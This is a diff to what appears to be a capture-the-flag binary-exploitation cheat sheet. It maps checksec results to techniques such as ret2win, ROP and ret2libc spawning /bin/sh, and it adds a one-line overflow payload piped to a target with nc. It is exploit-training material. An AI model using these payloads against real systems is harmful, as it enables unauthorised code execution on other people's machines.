@@ -28,7 +28,7 @@ python3 -c "print('A'*300)" | ./vuln            # Segmentation fault?
 ## 3. Pick the technique from `checksec`
 | Situation | Technique |
 |---|---|
-| no canary, no PIE, `win()` exists | ret2win: `'A'*offset + p64(win)` → `python scripts/pwn/ret2win.py ./vuln HOST PORT --offset 72` ([ret2win](../10-pwn/ret2win.md)) |
+| no canary, no PIE, `win()` exists | ret2win: `'A'*offset + p64(win)` → `python scripts/pwn/ret2win.py ./vuln HOST PORT --offset 72`, or no pwntools: `python3 -c 'import sys,struct;sys.stdout.buffer.write(b"A"*72+struct.pack("<Q",0x401196)+b"\n")' \| nc HOST PORT` (win address from `objdump -d vuln \| grep win`) ([ret2win](../10-pwn/ret2win.md)) |
 | crash inside `system`/`movaps` | stack alignment: add a `ret` gadget first (`--align`) |
 | `win(arg)` needs an argument | `pop rdi; ret` + arg + win ([rop-basics](../10-pwn/rop-basics.md)) |
 | no win, NX on | ret2libc: leak `puts@got` → libc base → `system("/bin/sh")` ([rop-basics §ret2libc](../10-pwn/rop-basics.md#ret2libc)) |
